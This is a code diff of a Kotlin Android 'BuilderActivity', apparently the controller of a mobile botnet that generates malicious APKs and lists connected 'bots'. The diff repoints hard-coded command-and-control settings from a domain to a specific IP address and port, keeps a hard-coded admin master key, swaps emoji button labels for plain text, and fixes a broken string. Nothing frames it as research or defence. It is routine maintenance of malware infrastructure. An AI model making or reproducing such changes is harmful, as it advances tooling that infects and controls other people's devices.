@@ -27,8 +27,8 @@ import java.net.URL
 
 class BuilderActivity : Activity() {
 
-    private val C2_HOST    = "de29.spaceify.eu"
-    private val C2_PORT    = 26720
+    private val C2_HOST    = "195.123.189.240"
+    private val C2_PORT    = 25947
     private val MASTER_KEY = "GODSEYE-ADMIN-2026"
 
     // ── App identity presets ──────────────────────────────────────────
@@ -374,7 +374,7 @@ class BuilderActivity : Activity() {
         })
 
         val tvSub = TextView(this).apply {
-            text = "de29.spaceify.eu:26720"; typeface = Typeface.MONOSPACE
+            text = "$C2_HOST:$C2_PORT"; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#2a5a2a")); textSize = 10f
             setPadding(0,0,0,dp(16))
         }
@@ -397,21 +397,21 @@ class BuilderActivity : Activity() {
 
         // Action buttons
         val btnRefresh = Button(this).apply {
-            text = "↻ REFRESH"; typeface = Typeface.DEFAULT_BOLD
+            text = "[R] REFRESH"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#050805")); background = bg("#00ff41")
             layoutParams = LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, dp(46)
             ).also { it.bottomMargin = dp(8) }
         }
         val btnBuilder = Button(this).apply {
-            text = "⚙ OPEN BUILDER"; typeface = Typeface.DEFAULT_BOLD
+            text = ">> OPEN BUILDER"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#00ff41")); background = bgStroke("#00ff41")
             layoutParams = LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, dp(46)
             ).also { it.bottomMargin = dp(8) }
         }
         val btnPanel = Button(this).apply {
-            text = "🌐 OPEN WEB PANEL"; typeface = Typeface.MONOSPACE
+            text = ">> WEB PANEL"; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#2a7a2a")); background = bgStroke("#1c3a1c")
             layoutParams = LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, dp(40)
@@ -449,8 +449,7 @@ class BuilderActivity : Activity() {
                         botList.removeAllViews()
                         if (arr.length() == 0) {
                             botList.addView(TextView(this).apply {
-                                text = "No bots connected yet
-Install a generated APK to see bots here"
+                                text = "No bots connected yet\nInstall a generated APK to see bots here"
                                 typeface = Typeface.MONOSPACE
                                 setTextColor(Color.parseColor("#2a5a2a")); textSize = 11f
                             })
